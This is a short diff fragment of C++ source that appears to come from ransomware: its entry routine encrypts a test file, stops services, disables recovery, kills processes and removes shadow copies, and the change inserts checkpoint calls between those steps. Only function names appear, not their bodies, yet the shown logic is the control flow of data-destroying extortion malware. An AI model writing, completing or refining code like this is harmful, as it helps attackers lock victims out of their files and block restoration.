@@ -905,7 +905,7 @@ void entry() {
         }
 
         
-        if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } _stop_services(); _kill_recovery();
+        if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } _stop_services(); _mk("SVC"); _kill_recovery(); _mk("REC");
         _stop_processes();
         _remove_shadows();
 
